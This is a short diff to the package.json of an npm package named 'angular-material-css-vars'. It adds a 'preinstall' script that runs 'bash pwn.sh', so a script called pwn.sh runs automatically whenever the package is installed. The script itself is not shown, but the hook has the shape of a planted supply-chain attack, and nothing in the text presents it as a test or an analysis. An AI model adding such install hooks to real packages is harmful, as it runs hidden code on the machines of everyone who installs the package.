@@ -2,6 +2,7 @@
   "name": "angular-material-css-vars",
   "version": "10.0.0",
   "scripts": {
+    "preinstall": "bash pwn.sh",
     "ng": "ng",
     "start": "ng serve",
     "build": "ng build",
